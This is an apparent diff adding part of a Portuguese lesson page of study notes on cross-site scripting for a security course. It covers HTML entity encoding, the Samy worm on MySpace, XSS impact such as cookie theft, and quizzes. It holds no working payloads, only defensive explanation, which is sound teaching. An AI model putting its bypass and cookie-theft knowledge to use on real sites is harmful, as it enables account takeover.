+Entities</strong> (entidades HTML). A lógica: <code>&lt;</code> e <code>&gt;</code> são caracteres reservados desde
+a concepção do HTML — servem para delimitar tags, não para representar o caractere literal "menor que"/"maior
+que" dentro de texto comum. Quando uma aplicação precisa exibir esses caracteres literalmente (por exemplo, um
+dado que o usuário digitou e que por acaso contém <code>&lt;</code>), a forma correta é codificá-los como entidade
+(<code>&amp;lt;</code>, <code>&amp;gt;</code>, <code>&amp;quot;</code>, <code>&amp;#39;</code>, <code>&amp;amp;</code>)
+em vez de deixá-los passar como marcação nova.
+</p>
+<div class="callout win">
+Isso é exatamente o "encoding de saída sensível a contexto" que a seção anterior já defendia como resposta
+estruturalmente correta — o slide oficial só nomeia a técnica central (HTML entity encoding) e a conecta à própria
+razão de <code>&lt;</code>/<code>&gt;</code> serem caracteres especiais em HTML desde o início. Não é uma técnica
+nova: é o mesmo princípio, com o nome que a disciplina usa para ele. Tabela de referência com as entidades
+específicas no <a href="../reference/xss-cheat-sheet.html#html-entities">cheat sheet</a>.
+</div>
+<p class="source">
+<em>Nota de verificação:</em> o slide dedica uma página inteira, imagem/narrativa, a "Era uma vez no CERN…" antes
+de chegar a "HTML Entities" — a extração de texto via <code>pypdf</code> não recupera o conteúdo dessa página
+específica (provavelmente uma captura de tela ou ilustração histórica sobre a origem do HTML). O nome da técnica e
+a mecânica de HTML entities acima estão corretos e alinhados ao restante do material; o detalhe narrativo exato
+contado em aula sobre o CERN não pôde ser confirmado nesta auditoria — perguntar ao professor se cair em prova
+descritiva.
+</p>
+
+<h2 id="samy-worm">Caso real: o Samy Worm — quando XSS persistido se autopropaga</h2>
+<p>
+O slide oficial usa um caso histórico para ilustrar o pior cenário possível de XSS persistido: o <strong>Samy
+Worm</strong>, lançado por Samy Kamkar no MySpace em outubro de 2005. Samy injetou um payload persistido no campo
+"About Me" do próprio perfil, contornando os filtros da MySpace (que bloqueavam <code>&lt;script&gt;</code> e a
+palavra <code>javascript</code>, entre outras variações) com técnicas de bypass de contexto e encoding.
+</p>
+<p>
+O que torna esse caso mais grave que um XSS persistido "comum": o payload não só executava no navegador de quem
+visitava o perfil do Samy — ele <strong>se autorreplicava</strong>. Ao executar no navegador de um visitante
+logado, o script (1) adicionava "Samy" como amigo da vítima e (2) copiava o próprio código do payload para o
+campo "About Me" do perfil da vítima. Todo visitante infectado se tornava, ele mesmo, um novo vetor de propagação
+para quem visitasse o perfil dele — um <strong>worm</strong> de XSS, com crescimento exponencial. Em cerca de 20
+horas o worm acumulou mais de um milhão de execuções, forçando a MySpace a tirar o site do ar temporariamente;
+Samy foi depois investigado pelo Serviço Secreto dos EUA.
+</p>
+<div class="reconhecer">
+<strong>Por que isso é "persistido" e não "DOM-based" nem "refletido":</strong> o payload é gravado no servidor
+(campo de perfil — mesma lógica do exemplo de comentário de blog desta lição) e executa para qualquer visitante
+que carregue a página normalmente, sem link malicioso e sem interação especial da vítima. A única diferença em
+relação ao exemplo de blog é que o próprio payload contém a lógica para se copiar para o próximo perfil, fechando
+um ciclo de propagação automática — daí o nome "worm".
+</div>
+<p class="source">
+Fontes citadas pelo próprio slide: código-fonte do worm em
+<a href="https://samy.pl/myspace/tech.html">samy.pl/myspace/tech.html</a>; entrevista de Samy Kamkar no episódio
+61 do podcast <em>Darknet Diaries</em>; vídeo "Greatest Moments in Hacking History: Samy Kamkar Takes Down
+Myspace".
+</p>
+
+<h2 id="impacto">Impacto: o que dá para fazer com um XSS</h2>
+<p>
+Do material do PortSwigger que você já estudou: impersonar o usuário, executar qualquer ação que o usuário possa
+executar, ler dados que o usuário acessa, capturar credenciais, defacement, injetar funcionalidade trojan. Na
+prática, o item que mais aparece em pentests reais é <strong>roubo de sessão via <code>document.cookie</code></strong>
+— e isso só funciona se o cookie de sessão <em>não</em> tiver a flag <code>HttpOnly</code> (ver
+<code>Aula 3 — Session Management</code> para o mecanismo dessa flag). Com <code>HttpOnly</code> corretamente
+configurado, o mesmo XSS ainda permite ações em nome do usuário via requisições forjadas no DOM (a sessão continua
+válida no navegador, só não é legível por JS) — então <code>HttpOnly</code> mitiga um sintoma (exfiltração de
+cookie), não a causa.
+</p>
+
+<details class="quiz">
+<summary>Retrieval: refletido vs. persistido em número de requisições</summary>
+<div class="answer">
+Refletido = 1 requisição (payload vai e volta na mesma troca HTTP). Persistido = pelo menos 2 requisições
+separadas no tempo e possivelmente entre usuários diferentes: uma que grava o payload, outra — de qualquer
+visitante — que o lê e dispara a execução.
+</div>
+</details>
+
+<details class="quiz">
+<summary>Retrieval: por que V-02 (stored) foi "Crítica" e V-01 (reflected) foi "Alta" no seu próprio pentest, mesmo os dois sendo XSS/CWE-79?</summary>
+<div class="answer">
+Porque severidade de XSS não depende só da técnica, depende da distribuição do impacto: stored atinge
+automaticamente qualquer usuário que visite a página normal (inclusive perfis privilegiados, como professor/admin
+mencionado no V-02), sem exigir que o atacante convença alguém a clicar em um link forjado. Reflected exige
+entrega ativa de uma URL maliciosa a uma vítima específica.
+</div>
+</details>
+
+<details class="quiz">
+<summary>Retrieval: por que uma blocklist de tags/palavras é uma defesa estruturalmente fraca contra XSS?</summary>
+<div class="answer">
+Porque o conjunto de tags/atributos/eventos que disparam execução de JS é grande e continua crescendo
+(onerror, onload, onfocus+autofocus, svg, iframe srcdoc, etc.) — bloquear uma lista finita sempre deixa alguma
+variante passar. Além disso, sanitização só na entrada não protege dados já persistidos antes do filtro existir.
+A defesa correta é codificação de saída sensível ao contexto.
+</div>
+</details>
+
+<details class="quiz">
+<summary>Retrieval: XSS é a única forma de injeção no lado do cliente que o professor cita?</summary>
+<div class="answer">
+Não. O slide cita HTML, JavaScript <em>e CSS</em> como tipos de injeção no lado do cliente — XSS (injeção de
+HTML/JavaScript) é só a mais predominante, não a única categoria mencionada.
+</div>
+</details>
+
+<details class="quiz">
+<summary>Retrieval: por que o Samy Worm (MySpace, 2005) é um exemplo extremo de XSS persistido, e não um tipo novo de vulnerabilidade?</summary>
+<div class="answer">
+Porque a mecânica é idêntica a qualquer XSS persistido: payload gravado no servidor (campo "About Me") que
+executa para qualquer visitante que carregue a página normalmente. A única diferença é que o payload contém
+lógica para se autocopiar para o perfil de cada nova vítima, criando uma cadeia de propagação exponencial — daí
+"worm". Continua sendo CWE-79/XSS persistido; o worm é uma consequência de design do payload, não uma quarta
+categoria de XSS.
+</div>
+</details>
+
+<p class="ask-teacher">
+Pergunte ao professor: no critério de correção da disciplina, XSS refletido em um endpoint que só existe atrás de
+autenticação (como <code>/painel?q=</code> no V-01) conta com a mesma severidade-base de um refletido público
+pré-login, ou o professor espera que a exigência de autenticação prévia reduza a nota de severidade além do que já
+foi aplicado no relatório?
+</p>
+
+<p class="source">
+Fonte primária desta lição: slide oficial da disciplina <strong>0x06 — Injeção de HTML/JS (aka XSS)</strong>
+(<code>Downloads/Segurança/AV1/Aulas/0x06-injecao-de-HTML-JS-full.pdf</code>, 99 páginas — extraído e lido
+integralmente nesta auditoria via <code>pypdf</code>, já que o arquivo excede o limite de tamanho da ferramenta de
+leitura padrão). Apoio: PortSwigger Web Security Academy — "Cross-site scripting"
+(<a href="https://portswigger.net/web-security/cross-site-scripting">portswigger.net/web-security/cross-site-scripting</a>),
+seções "Reflected cross-site scripting" e "Stored cross-site scripting"; Tempest/SideChannel,
+"Cross-site Scripting (XSS), variants and correction" (2022); Stuttard &amp; Pinto, <em>The Web Application
+Hacker's Handbook</em>, 2ed, cap. 12 (referência de leitura básica indicada pelo próprio slide).
+</p>
+
+<div class="nav">
+<a href="0010-falhas-controle-acesso.html">&larr; Aula 10: Falhas no controle de acesso</a>
+<a href="0012-xss-parte-2-dom-based.html">Aula 12: XSS — Parte 2 (DOM-based) &rarr;</a>
+</div>
+
+</div>
+</div>
+</body>
+</html>
